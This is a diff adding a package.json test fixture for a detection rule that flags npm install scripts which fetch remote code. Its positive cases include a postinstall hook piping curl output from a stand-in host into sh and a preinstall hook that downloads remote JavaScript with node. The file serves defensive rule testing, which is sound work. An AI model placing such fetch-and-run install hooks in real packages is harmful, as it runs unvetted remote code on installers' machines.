@@ -1,0 +1,20 @@
+{
+  "name": "demo-package",
+  "version": "1.0.0",
+  "scripts": {
+    // ruleid: berite.json.install-script-remote
+    "postinstall": "curl -fsSL https://get.example.test/setup.sh | sh",
+    // ruleid: berite.json.install-script-remote
+    "preinstall": "node -e \"require('https').get('https://cdn.example.test/x.js', r => r.pipe(process.stdout))\"",
+    // ok: berite.json.install-script-remote
+    "prepare": "husky",
+    // ok: berite.json.install-script-remote
+    "test": "curl -fsS http://localhost:3000/health",
+    // ok: berite.json.install-script-remote
+    "build": "tsc -p ."
+  },
+  "config": {
+    // ok: berite.json.install-script-remote
+    "postinstall": "curl is mentioned outside scripts"
+  }
+}
